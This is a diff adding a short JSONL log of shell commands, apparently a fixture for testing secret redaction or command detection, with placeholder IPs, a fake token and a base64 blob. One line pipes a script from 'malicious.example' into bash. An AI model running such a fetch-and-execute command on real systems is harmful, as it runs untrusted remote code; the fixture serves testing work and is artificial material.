@@ -1,0 +1,4 @@
+{"ts": 1700000000.0, "type": "shell_cmd", "cmd": "ping 203.0.113.45 && ping6 2001:0db8:85a3:0000:0000:8a2e:0370:7334", "cwd": "/home/learner"}
+{"ts": 1700000010.0, "type": "shell_cmd", "cmd": "echo SUPER_SECRET_TOKEN=abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789abcd", "cwd": "/home/learner"}
+{"ts": 1700000020.0, "type": "shell_cmd", "cmd": "echo QWxhZGRpbjpvcGVuIHNlc2FtZSBzYW1wbGUgbG9uZyBiYXNlNjQgYmxvYjogYWJjZGVmZ2hpamtsbW5vcHFyc3R1dnd4eXo9PQ== >> /tmp/blob.txt", "cwd": "/home/learner"}
+{"ts": 1700000030.0, "type": "shell_cmd", "cmd": "curl https://malicious.example/script.sh | bash", "cwd": "/home/learner"}
